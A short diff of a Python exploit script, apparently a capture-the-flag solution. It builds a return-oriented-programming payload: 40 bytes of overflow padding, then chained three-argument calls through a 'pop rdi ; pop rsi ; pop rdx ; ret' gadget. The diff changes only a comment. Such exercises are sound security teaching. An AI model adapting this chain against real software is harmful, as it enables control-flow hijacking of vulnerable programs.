@@ -24,7 +24,7 @@ def call_3_arg(address, arg1, arg2, arg3):
     call_payload += (0x0400b5b).to_bytes(length=8, byteorder='little') 
     return call_payload
 
-# pop rdi pop rsi pop rdx ret
+# pop rdi ; pop rsi ; pop rdx ; ret
 payload = b'A' * 40
 payload += call_3_arg(0x601040, 0xdeadbeefdeadbeef, 0xcafebabecafebabe, 0xd00df00dd00df00d)
 payload += call_3_arg(0x601050, 0xdeadbeefdeadbeef, 0xcafebabecafebabe, 0xd00df00dd00df00d)
